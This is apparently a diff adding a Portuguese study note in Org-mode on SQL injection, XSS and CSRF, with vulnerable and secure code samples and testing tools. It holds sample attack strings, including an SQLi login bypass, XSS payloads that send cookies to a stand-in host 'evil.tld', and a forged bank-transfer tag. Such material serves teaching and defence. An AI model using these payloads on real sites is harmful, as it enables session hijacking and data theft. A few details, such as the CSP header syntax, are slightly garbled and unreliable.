@@ -1,0 +1,223 @@
+* SQL Injection
+** Exemplo
+*** Query esperada
+#+begin_src sql
+SELECT * FROM users
+  WHERE email = ? AND password = ?;
+#+end_src
+
+*** Query injetada
+#+begin_src sql
+SELECT * FROM users
+  WHERE email = '' OR '1'='1'; --' AND password = '';
+#+end_src
+
+
+** Canais
+*** In-band
+**** Error-based
+Mensagens revelam estrutura
+
+**** Union-based
+#+begin_src sql
+UNION SELECT user, pass;
+#+end_src
+
+*** Blind
+**** Boolean-based
+#+begin_src sql
+AND 1=1 / AND 1=2
+#+end_src
+
+**** Time-based
+#+begin_src sql
+IF(condicao, SLEEP(5), 0)
+#+end_src
+
+*** Out-of-band
+**** DNS / HTTP
+Exfiltração por canal externo quando a resposta direta é bloqueada.
+
+
+** Prevenção
+Jamais insira inputs diretamente nas queries SQL.
+
+*** Exemplos
+**** Vulneráveis
+***** Python
+#+begin_src python
+query = "SELECT * FROM users WHERE id=" + user​_id
+cursor.execute(query)
+#+end_src
+
+***** Java
+#+begin_src java
+stmt.executeQuery("... id=" + id);
+#+end_src
+
+**** Seguros
+***** Python
+#+begin_src python
+cursor.execute("SELECT * FROM users WHERE id=%s", user​_id)
+#+end_src
+
+***** Java
+#+begin_src java
+ps.setInt(1, id);
+ps.executeQuery();
+#+end_src
+
+*** Recomendações
+- configuração apropriada de ORMs
+- validação de inputs
+- WAF
+- privilégio mínimo no banco
+- logs e alertas
+
+
+* XSS
+Código executado através do navegador da vítima.
+
+** Exemplo
+#+begin_src http :pretty
+GET /busca?q=<script>fetch("/steal?c="+document.cookie)</script>
+#+end_src
+#+begin_src js
+resultado.innerHTML = location.hash.substring(1);
+#+end_src
+
+- Reflected: payload volta na resposta;
+- Storage: payload persiste no servidor;
+- DOM-based: DOM é alterado no cliente.
+Impacto: cookies, localStorage, DOM e sessões autenticadas.
+
+** Payloads reais e bypasses
+*** Comentário armazenado
+#+begin_src html
+<img src="x" onerror="fetch('https://evil.tld/c?c='+document.cookie)">
+Bypass: <svg onload=alert(1)>
+#+end_src
+
+*** DOM XSS
+#+begin_src js
+const q = location.hash.slice(1);
+result.innerHTML = q;
+
+// fragmento
+// <img src="x" onerror="fetch(...)">
+#+end_src
+
+*** Network / exfiltração
+O cookie capturado pode permitir sequestro de sessão.
+#+begin_src http :pretty
+GET https://evil.tld/c?c=session%3D8fa2...
+#+end_src
+
+#+results:
+#+begin_example
+204 No Content
+#+end_example
+
+** Prevenção
+*** Output encoding
+| Caractere | resultado |
+|-----------+-----------|
+| <         | &lt;      |
+| >         | &gt;      |
+| &         | &amp;     |
+| "         | &quot;    |
+| '         | &#x27;    |
+
+*** Defina headers em cada requisição
+#+begin_src http :pretty
+Content-Security-Policy: default-src='self'; script-src='self'; object-src='none'
+Set-Cookie: session=...; HttpOnly; Secure; SameSite=Strict
+#+end_src
+- codifique a saída;
+- use textContent;
+- sanitize com biblioteca confiável;
+- evite ~eval~;
+- restrinja innerHTML.
+
+
+* CSRF
+Cookie enviado pelo navegador sem conhecimento do alvo.
+XSS lê e altera dados no site legítimo; CSRF executa uma ação em nome da vítima em site copiado.
+
+** Sequência de ataque
+1. Atacante publica página forjada;
+2. Vítima autenticada acessa;
+3. Banco aceita cookie inválido.
+
+** Exemplo
+#+begin_src html
+<img src="https://banco.tld/transferir?para=atacante&valor=5000">
+<form action="/transferir" method="POST">...</form>
+#+end_src
+
+** Prevenção
+A requisição precisa provar intenção, não apenas autenticação.
+
+#+begin_src js-jsx
+<input type="hidden" name="csrf" value={{ token }} />
+
+const mode: "STRICT" | "LAX" | "NONE" = "STRICT";
+
+fetch("/api", {
+  headers: { "X-CSRF-Token": token },
+  mode
+});
+
+server.validate(token, session);
+#+end_src
+O modo de validação pode utilizar os seguientes valores:
+1. STRICT: não envia cross-site;
+2. LAX: envio limitado em navegação;
+3. NONE: exige Secure; maior risco.
+
+*** Para APIs stateless
+- Double Submit Cookie;
+- validação de Origin/Referer;
+- CORS restritivo nos endpoints sensíveis.
+
+
+* Comparação de ataques
+| Ataque | Vetor              | Alvo             | Dado / Ação  | Mitigação-chave        |
+|--------+--------------------+------------------+--------------+------------------------|
+| SQLi   | input em query     | banco            | dados        | queries parametrizadas |
+| XSS    | HTML / JS          | browser          | sessão / DOM | encoding + CSP         |
+| CSRF   | requisição forjada | ação autenticada | integridade  | token + SameSite       |
+
+** Possível encadeamento
+1. SQLi expõe credenciais;
+2. XSS sequestra sessão;
+3. CSRF executa ações.
+
+
+* Ferramentas de teste
+Uso ético e autorizado, segundo a Lei 14.155/2021.
+
+- sqlmap
+  ~sqlmap -u URL --dbs~
+- OWASP ZAP
+  - proxy
+  - Active Scan
+  - CI/CD
+- Burp Community
+  - proxy
+  - Repeater
+  - Decoder
+- DVWA
+  =dvwa.co.uk=
+- WebGoat
+  =webgoat.github.io=
+- Hack The Box
+  =hackthebox.com=
+- TryHackMe
+  =tryhackme.com=
+
+
+* Medidas para cada caso
+- SQLi: parametrizar;
+- XSS: codificar;
+- CSRF: validar intenção.
